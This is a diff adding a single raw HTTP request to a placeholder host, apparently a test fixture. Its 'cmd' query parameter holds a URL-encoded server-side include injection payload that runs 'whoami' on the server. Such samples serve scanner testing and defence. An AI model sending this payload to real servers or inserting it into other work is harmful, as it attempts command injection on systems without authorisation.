@@ -1,0 +1,4 @@
+GET /a?cmd=%3C%21--%2B%23exec%2Bcmd%3D%22whoami%22%2B--%3E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
